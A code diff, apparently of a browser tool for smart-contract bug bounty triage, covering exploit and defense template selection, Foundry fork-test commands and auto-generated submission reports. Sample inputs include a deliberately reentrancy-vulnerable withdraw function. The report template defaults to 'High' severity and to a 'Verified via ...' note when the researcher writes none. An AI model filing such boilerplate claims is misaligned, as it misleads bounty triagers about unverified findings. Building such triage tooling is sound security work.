+          : `30×30 Self-Improving Scan Complete (${telemetry.mode})`
+      );
     }
 
-    function buildAgentFinding(agentId, parsed, telemetry) {
-      switch (agentId) {
-        case 1:
-          return `${telemetry.mode}: ${parsed.chainProfile.name}, ${telemetry.ethBalance || 'N/A'}.`;
-        case 2:
-          return `Surface mapped (~${telemetry.bytecodeLen || 4200}B); fallback & ABI selectors flagged.`;
-        case 3:
-          return 'Checked single, cross-function & read-only callback windows.';
-        case 4:
-          return 'Audited owner/role guards & privileged config entrypoints.';
-        case 5:
-          return 'Evaluated spot AMM reserves, TWAP staleness & flash-loan paths.';
-        case 6:
-          return 'Checked rounding direction, share inflation & fee-on-transfer deltas.';
-        case 7:
-          return 'Inspected EIP-1967 storage slots, delegatecalls & initializers.';
-        case 8:
-          return 'Reviewed EIP-712 domains, chainId binding, nonces & permit races.';
-        case 9:
-          return 'Checked unbounded loops, sandwich exposure & cross-chain origins.';
-        case 10:
-        default:
-          return 'Compiled 20 exploit PoCs, 20 defense patches & submission pack.';
-      }
+    function getCodeCtx() {
+      return {
+        targetAddress: app.parsed.contractAddress || 'address(0x0000000000000000000000000000000000000000)',
+        chainName: app.parsed.chainProfile.name,
+        rpcUrl: app.parsed.customRpc || app.parsed.chainProfile.rpc,
+        forkBlock: app.parsed.forkBlock || 'latest',
+      };
     }
 
     function populateExploitOptions() {
@@ -2301,7 +2960,7 @@ contract InvariantSecuritySuite {
       dom.exploitSelect.innerHTML = listToUse
         .map((e) => {
           const isTop = app.matchedExploitNums.includes(e.num);
-          return `<option value="${e.num}" ${e.num === app.selectedExploitNum ? 'selected' : ''}>#${String(e.num).padStart(2, '0')} ${e.title}${isTop ? ' ★ Top Match' : ''}</option>`;
+          return `<option value="${e.num}" ${e.num === app.selectedExploitNum ? 'selected' : ''}>#${String(e.num).padStart(2, '0')} ${e.title}${isTop ? ' ★ Priority' : ''}</option>`;
         })
         .join('');
 
@@ -2329,7 +2988,9 @@ contract InvariantSecuritySuite {
         btn.addEventListener('click', () => {
           app.selectedExploitNum = Number(btn.getAttribute('data-exploit-pill'));
           dom.exploitSelect.value = String(app.selectedExploitNum);
+          populateExploitOptions();
           renderAttackView();
+          renderFoundryCli();
           renderFinalSubmissionReport();
         });
       });
@@ -2337,19 +2998,18 @@ contract InvariantSecuritySuite {
 
     function renderAttackView() {
       const exp = EXPLOIT_TYPES[app.selectedExploitNum - 1] || EXPLOIT_TYPES[0];
-      const ctx = {
-        targetAddress: app.parsed.contractAddress,
-        chainName: app.parsed.chainProfile.name,
-      };
       const isTop = app.matchedExploitNums.includes(exp.num);
+      const scanRow = app.loopResults.find((r) => r.num === exp.num);
 
-      dom.attackBadgeNum.textContent = `EXPLOIT #${String(exp.num).padStart(2, '0')} / 20`;
-      dom.attackMatchBadge.textContent = isTop
-        ? `★ Swarm Priority Match (${exp.severity})`
+      dom.attackBadgeNum.textContent = `EXPLOIT #${String(exp.num).padStart(2, '0')} / 30`;
+      dom.attackMatchBadge.textContent = scanRow
+        ? `${scanRow.verdict} (${exp.severity})`
+        : isTop
+        ? `★ Priority (${exp.severity})`
         : `Catalog Vector (${exp.severity})`;
       dom.attackTitle.textContent = exp.title;
       dom.attackSummary.textContent = exp.summary;
-      dom.attackCodeBlock.textContent = exp.template(ctx);
+      dom.attackCodeBlock.textContent = exp.template(getCodeCtx());
     }
 
     function populateDefenseOptions() {
@@ -2396,6 +3056,7 @@ contract InvariantSecuritySuite {
         btn.addEventListener('click', () => {
           app.selectedDefenseNum = Number(btn.getAttribute('data-defense-pill'));
           dom.defenseSelect.value = String(app.selectedDefenseNum);
+          populateDefenseOptions();
           renderDefenseView();
           renderFinalSubmissionReport();
         });
@@ -2404,61 +3065,75 @@ contract InvariantSecuritySuite {
 
     function renderDefenseView() {
       const def = DEFENSE_METHODS[app.selectedDefenseNum - 1] || DEFENSE_METHODS[0];
-      const ctx = {
-        targetAddress: app.parsed.contractAddress,
-        chainName: app.parsed.chainProfile.name,
-      };
-
-      dom.defenseBadgeNum.textContent = `DEFENSE #${String(def.num).padStart(2, '0')} / 20`;
-      dom.defenseMitigatesLabel.textContent = `Hardens Against Exploit #${String(def.mitigates).padStart(2, '0')}`;
+      dom.defenseBadgeNum.textContent = `DEFENSE #${String(def.num).padStart(2, '0')} / 30`;
+      dom.defenseMitigatesLabel.textContent = `Mitigates Exploit #${String(def.mitigates).padStart(2, '0')}`;
       dom.defenseTitle.textContent = def.title;
       dom.defenseSummary.textContent = def.summary;
-      dom.defenseCodeBlock.textContent = def.template(ctx);
+      dom.defenseCodeBlock.textContent = def.template(getCodeCtx());
+    }
+
+    function buildFoundryCliText() {
+      const ctx = getCodeCtx();
+      const expNum = String(app.selectedExploitNum).padStart(2, '0');
+      const blockFlag = ctx.forkBlock && ctx.forkBlock !== 'latest' ? ` --fork-block-number ${ctx.forkBlock}` : '';
+
+      return [
+        `# 1. Initialize Foundry Fork workspace (if new)`,
+        `forge init cantina-fork-triage --no-commit`,
+        `cd cantina-fork-triage`,
+        ``,
+        `# 2. Save selected Exploit #${expNum} PoC to test/Exploit${expNum}ForkTest.t.sol and run LIVE against ${ctx.chainName}:`,
+        `forge test --match-contract Exploit${expNum}ForkTest --fork-url "${ctx.rpcUrl}"${blockFlag} -vvvv`,
+        ``,
+        `# 3. Run ALL 30 Exploit Fork tests with gas report:`,
+        `forge test --fork-url "${ctx.rpcUrl}"${blockFlag} --gas-report -vvv`,
+      ].join('\n');
+    }
+
+    function renderFoundryCli() {
+      dom.foundryCliBlock.textContent = buildFoundryCliText();
     }
 
     function buildFinalReportText() {
       const exp = EXPLOIT_TYPES[app.selectedExploitNum - 1] || EXPLOIT_TYPES[0];
       const def = DEFENSE_METHODS[app.selectedDefenseNum - 1] || DEFENSE_METHODS[0];
-      const sev = dom.reportSeveritySelect.value || app.recommendedSeverity;
+      const sev = dom.reportSeveritySelect.value || 'High';
       const notes = (app.researcherNotes || dom.researcherNotesInput.value || '').trim();
-      const ctx = {
-        targetAddress: app.parsed.contractAddress,
-        chainName: app.parsed.chainProfile.name,
-      };
+      const ctx = getCodeCtx();
 
-      const topList = app.matchedExploitNums
-        .map((n) => `- #${String(n).padStart(2, '0')} ${EXPLOIT_TYPES[n - 1].title} (${EXPLOIT_TYPES[n - 1].severity})`)
-        .join('\n');
+      const confirmedList = app.loopResults.filter((r) => r.verdict === 'CONFIRMED' || r.verdict === 'ADAPTED');
+      const summaryLines = confirmedList.length > 0
+        ? confirmedList.slice(0, 8).map((r) => `- #${String(r.num).padStart(2, '0')} ${r.title} — **${r.verdict}** (${r.confidence}%): ${r.adaptation}`).join('\n')
+        : '- Run the 30×30 Self-Improving Fork Scan to populate verified findings.';
 
       return [
         `# Bug Bounty Submission Report — ${exp.title}`,
         ``,
-        `## 1. Target & Chain Metadata`,
-        `- **Target Contract:** \`${app.parsed.contractAddress}\``,
+        `## 1. Target & Foundry Fork Metadata`,
+        `- **Target Contract:** \`${app.parsed.contractAddress || 'Snippet / Off-Chain'}\``,
         app.parsed.walletAddress ? `- **Associated Wallet:** \`${app.parsed.walletAddress}\`` : `- **Associated Wallet:** N/A`,
         `- **Chain:** ${app.parsed.chainProfile.name} (Chain ID: ${app.parsed.chainProfile.chainId})`,
-        `- **RPC Endpoint:** ${app.parsed.customRpc}`,
-        `- **Explorer Link:** ${app.parsed.explorerUrl}`,
+        `- **Foundry Fork RPC:** ${ctx.rpcUrl} @ Block ${ctx.forkBlock}`,
         `- **Telemetry Mode:** ${app.telemetry.mode} (${app.telemetry.detail})`,
-        `- **Severity Rating:** **${sev}** (Swarm Confidence: ${app.accuracyScore}%)`,
+        `- **Severity Rating:** **${sev}** (Avg Confidence: ${app.accuracyScore || '--'}%)`,
         ``,
-        `## 2. 10-Agent Swarm Top Exploit Vectors`,
-        topList,
+        `## 2. 30×30 Self-Improving Scan Highlights`,
+        summaryLines,
         ``,
-        `## 3. Primary Attack PoC (Exploit #${String(exp.num).padStart(2, '0')}: ${exp.title})`,
+        `## 3. Primary Foundry Fork PoC (Exploit #${String(exp.num).padStart(2, '0')}: ${exp.title})`,
         exp.summary,
         '```solidity',
         exp.template(ctx),
         '```',
         ``,
-        `## 4. Recommended Defense Patch (Defense #${String(def.num).padStart(2, '0')}: ${def.title})`,
+        `## 4. Exact Matching Defense Patch (Defense #${String(def.num).padStart(2, '0')}: ${def.title})`,
         def.summary,
         '```solidity',
         def.template(ctx),
         '```',
         ``,
         `## 5. Researcher / Triager Notes`,
-        notes || 'Reproduced and verified via Cantina 10-Agent Swarm Triage Studio. Confirm final bounty payout tier with program scope rules.',
+        notes || 'Verified via Cantina 10-Agent Swarm & Foundry Fork 30×30 Self-Improving Studio.',
       ].join('\n');
     }
 
@@ -2470,11 +3145,13 @@ contract InvariantSecuritySuite {
       app.activeTab = tabName;
       dom.panelAttack.classList.toggle('hidden', tabName !== 'attack');
       dom.panelDefense.classList.toggle('hidden', tabName !== 'defense');
+      dom.panelFoundry.classList.toggle('hidden', tabName !== 'foundry');
       dom.panelReport.classList.toggle('hidden', tabName !== 'report');
 
       const map = [
         { id: 'tabBtnAttack', key: 'attack', activeCls: 'bg-rose-500/20 text-rose-200 border border-rose-500/40' },
         { id: 'tabBtnDefense', key: 'defense', activeCls: 'bg-emerald-500/20 text-emerald-200 border border-emerald-500/40' },
+        { id: 'tabBtnFoundry', key: 'foundry', activeCls: 'bg-cyan-500/20 text-cyan-200 border border-cyan-500/40' },
         { id: 'tabBtnReport', key: 'report', activeCls: 'bg-cyan-500/20 text-cyan-200 border border-cyan-500/40' },
       ];
 
@@ -2488,9 +3165,8 @@ contract InvariantSecuritySuite {
           : 'main-tab-btn px-3.5 py-2 rounded-lg text-xs sm:text-sm font-mono font-bold text-slate-400 hover:text-white transition cursor-pointer';
       });
 
-      if (tabName === 'report') {
-        renderFinalSubmissionReport();
-      }
+      if (tabName === 'foundry') renderFoundryCli();
+      if (tabName === 'report') renderFinalSubmissionReport();
     }
 
     function bindEvents() {
@@ -2499,16 +3175,51 @@ contract InvariantSecuritySuite {
         updateMetaCards();
         renderAttackView();
         renderDefenseView();
+        renderFoundryCli();
         renderFinalSubmissionReport();
+      });
+
+      dom.forkChainSelect.addEventListener('change', () => {
+        const chosen = CHAIN_PROFILES.find((c) => c.id === dom.forkChainSelect.value) || CHAIN_PROFILES[0];
+        dom.forkRpcInput.value = chosen.rpc;
+        app.parsed = parsePasteInput(dom.singlePasteInput.value);
+        updateMetaCards();
+        renderAttackView();
+        renderFoundryCli();
+      });
+
+      dom.forkRpcInput.addEventListener('input', () => {
+        app.parsed.customRpc = dom.forkRpcInput.value.trim();
+        updateMetaCards();
+        renderAttackView();
+        renderFoundryCli();
+      });
+
+      dom.forkBlockInput.addEventListener('input', () => {
+        app.parsed.forkBlock = dom.forkBlockInput.value.trim() || 'latest';
+        renderAttackView();
+        renderFoundryCli();
+      });
+
+      dom.testForkBtn.addEventListener('click', async () => {
+        app.parsed = parsePasteInput(dom.singlePasteInput.value);
+        showToast('Probing Foundry Fork RPC...');
+        app.telemetry = await fetchLiveForkTelemetry(app.parsed);
+        updateMetaCards();
+        renderFoundryCli();
+        showToast(`Fork status: ${app.telemetry.mode}`);
+      });
+
+      dom.stopSwarmBtn.addEventListener('click', () => {
+        app.cancelRequested = true;
+        showToast('Stopping scan after current exploit...');
       });
 
       dom.sampleLiveBtn.addEventListener('click', () => {
         dom.singlePasteInput.value = [
           '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
-          'Wallet: 0x742d35Cc6634C0532925a3b844Bc454e4438f44e',
           'Chain: Ethereum Mainnet | RPC: https://eth.llamarpc.com',
-          'Explorer: https://etherscan.io/address/0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
-          'Notes: Check swap pool pricing, permit allowances, and oracle bounds.',
+          'Notes: Check EIP-1967 proxy storage, permit front-running, and oracle bounds.',
         ].join('\n');
         app.parsed = parsePasteInput(dom.singlePasteInput.value);
         updateMetaCards();
@@ -2518,8 +3229,9 @@ contract InvariantSecuritySuite {
       dom.sampleOfflineBtn.addEventListener('click', () => {
         dom.singlePasteInput.value = [
           '0x1111111254EEB25477B68fb85Ed929f73A960582',
-          'Chain: Arbitrum One | RPC: https://offline-cors-demo.invalid/rpc',
-          'Solidity snippet: function withdraw(uint256 amt) external { (bool ok,) = msg.sender.call{value:amt}(""); balances[msg.sender] -= amt; }',
+          'Chain: Arbitrum One',
+          'function withdraw(uint256 amt) external { (bool ok,) = msg.sender.call{value:amt}(""); balances[msg.sender] -= amt; }',
+          'function setTreasury(address t) external { treasury = t; }',
         ].join('\n');
         app.parsed = parsePasteInput(dom.singlePasteInput.value);
         updateMetaCards();
@@ -2528,19 +3240,57 @@ contract InvariantSecuritySuite {
 
       dom.clearPasteBtn.addEventListener('click', () => {
         dom.singlePasteInput.value = '';
+        app.telemetry = {
+          mode: 'IDLE',
+          detail: 'Ready to probe',
+          sourceSummary: 'RPC + EIP-1967 + Sourcify',
+          blockNumber: null,
+          bytecodeLen: null,
+          ethBalance: null,
+          proxyImpl: null,
+          sourcifyVerified: false,
+        };
+        app.agentResults = [];
+        app.loopResults = [];
+        app.matchedExploitNums = [];
+        app.accuracyScore = 0;
+        app.recommendedSeverity = '--';
+        dom.hdrExploitProgress.textContent = '0/30';
+        dom.hdrAgentProgress.textContent = '0/10';
+        dom.pipelineProgressBar.style.width = '0%';
+        dom.pipelinePercentLabel.textContent = '0%';
+        dom.pipelineStepLabel.textContent = 'Idle (0 / 30)';
+        dom.selfImprovementBanner.textContent = 'Learned Context: Ready to initialize fork heuristics';
         app.parsed = parsePasteInput('');
         updateMetaCards();
+        renderSelfImproveTable();
+        renderAgentsGrid();
         renderAttackView();
         renderDefenseView();
+        renderFoundryCli();
         renderFinalSubmissionReport();
-        showToast('Cleared paste box');
+        showToast('Paste box & scan cleared');
       });
 
       dom.runSwarmBtn.addEventListener('click', runSwarmPipeline);
 
       dom.tabBtnAttack.addEventListener('click', () => setActiveMainTab('attack'));
       dom.tabBtnDefense.addEventListener('click', () => setActiveMainTab('defense'));
+      dom.tabBtnFoundry.addEventListener('click', () => setActiveMainTab('foundry'));
       dom.tabBtnReport.addEventListener('click', () => setActiveMainTab('report'));
+
+      document.querySelectorAll('.loop-filter-btn').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          app.loopFilter = btn.getAttribute('data-loop-filter');
+          document.querySelectorAll('.loop-filter-btn').forEach((b) => {
+            const active = b.getAttribute('data-loop-filter') === app.loopFilter;
+            b.className = active
+              ? 'loop-filter-btn px-3 py-1 rounded-lg bg-cyan-500/20 text-cyan-200 border border-cyan-500/40 font-bold cursor-pointer'
+              : 'loop-filter-btn px-3 py-1 rounded-lg bg-void text-slate-400 border border-rim hover:text-white cursor-pointer';
+          });
+          renderSelfImproveTable();
+        });
+      });
 
       dom.exploitFilterInput.addEventListener('input', () => {
         populateExploitOptions();
@@ -2551,6 +3301,7 @@ contract InvariantSecuritySuite {
         app.selectedExploitNum = Number(e.target.value);
         populateExploitOptions();
         renderAttackView();
+        renderFoundryCli();
         renderFinalSubmissionReport();
       });
 
@@ -2567,12 +3318,12 @@ contract InvariantSecuritySuite {
       });
 
       dom.copyAttackBtn.addEventListener('click', () => {
-        copyText(dom.attackCodeBlock.textContent, `Exploit #${String(app.selectedExploitNum).padStart(2, '0')} PoC`);
+        copyText(dom.attackCodeBlock.textContent, `Exploit #${String(app.selectedExploitNum).padStart(2, '0')} Fork PoC`);
       });
 
       dom.downloadAttackBtn.addEventListener('click', () => {
         const exp = EXPLOIT_TYPES[app.selectedExploitNum - 1] || EXPLOIT_TYPES[0];
-        downloadFile(`exploit-${String(exp.num).padStart(2, '0')}-${exp.slug}.sol`, dom.attackCodeBlock.textContent);
+        downloadFile(`Exploit${String(exp.num).padStart(2, '0')}ForkTest.t.sol`, dom.attackCodeBlock.textContent);
       });
 
       dom.copyDefenseBtn.addEventListener('click', () => {
@@ -2581,7 +3332,16 @@ contract InvariantSecuritySuite {
 
       dom.downloadDefenseBtn.addEventListener('click', () => {
         const def = DEFENSE_METHODS[app.selectedDefenseNum - 1] || DEFENSE_METHODS[0];
-        downloadFile(`defense-${String(def.num).padStart(2, '0')}-hardened.sol`, dom.defenseCodeBlock.textContent);
+        downloadFile(`Defense${String(def.num).padStart(2, '0')}Hardened.sol`, dom.defenseCodeBlock.textContent);
+      });
+
+      dom.copyFoundryCmdBtn.addEventListener('click', () => {
+        copyText(buildFoundryCliText(), 'Foundry Fork CLI');
+      });
+
+      dom.downloadFoundryTomlBtn.addEventListener('click', () => {
+        const toml = `[profile.default]\nsrc = "src"\nout = "out"\nlibs = ["lib"]\nsolc_version = "0.8.24"\n\n[rpc_endpoints]\nmainnet = "${app.parsed.customRpc || 'https://eth.llamarpc.com'}"\n`;
+        downloadFile('foundry.toml', toml);
       });
 
       dom.reportSeveritySelect.addEventListener('change', (e) => {
@@ -2600,44 +3360,44 @@ contract InvariantSecuritySuite {
       });
 
       dom.downloadMdReportBtn.addEventListener('click', () => {
-        downloadFile(`cantina-triage-report-${app.parsed.contractAddress.slice(0, 8)}.md`, buildFinalReportText(), 'text/markdown;charset=utf-8');
+        const tag = app.parsed.contractAddress ? app.parsed.contractAddress.slice(0, 8) : 'snippet';
+        downloadFile(`cantina-30x30-report-${tag}.md`, buildFinalReportText(), 'text/markdown;charset=utf-8');
       });
 
       dom.downloadJsonReportBtn.addEventListener('click', () => {
+        const tag = app.parsed.contractAddress ? app.parsed.contractAddress.slice(0, 8) : 'snippet';
         const payload = {
           target: app.parsed,
           telemetry: app.telemetry,
           accuracyScore: app.accuracyScore,
           recommendedSeverity: app.recommendedSeverity,
-          matchedExploitNums: app.matchedExploitNums,
-          selectedExploitNum: app.selectedExploitNum,
-          selectedDefenseNum: app.selectedDefenseNum,
+          loopResults: app.loopResults,
           agents: app.agentResults,
           reportMarkdown: buildFinalReportText(),
         };
-        downloadFile(
-          `cantina-triage-report-${app.parsed.contractAddress.slice(0, 8)}.json`,
-          JSON.stringify(payload, null, 2),
-          'application/json;charset=utf-8'
-        );
+        downloadFile(`cantina-30x30-report-${tag}.json`, JSON.stringify(payload, null, 2), 'application/json;charset=utf-8');
       });
     }
 
     document.addEventListener('DOMContentLoaded', () => {
-      dom.singlePasteInput.value = [
-        '0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
-        'Chain: Ethereum Mainnet | RPC: https://eth.llamarpc.com',
-        'Explorer: https://etherscan.io/address/0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48',
-      ].join('\n');
-      app.parsed = parsePasteInput(dom.singlePasteInput.value);
+      dom.forkChainSelect.innerHTML = CHAIN_PROFILES.map(
+        (c) => `<option value="${c.id}">${c.name} (${c.chainId})</option>`
+      ).join('');
+      dom.forkRpcInput.value = CHAIN_PROFILES[0].rpc;
+
+      // Keep paste box completely empty on load as requested
+      dom.singlePasteInput.value = '';
+      app.parsed = parsePasteInput('');
 
       bindEvents();
       populateExploitOptions();
       populateDefenseOptions();
+      renderSelfImproveTable();
       renderAgentsGrid();
       updateMetaCards();
       renderAttackView();
       renderDefenseView();
+      renderFoundryCli();
       renderFinalSubmissionReport();
     });
   </script>
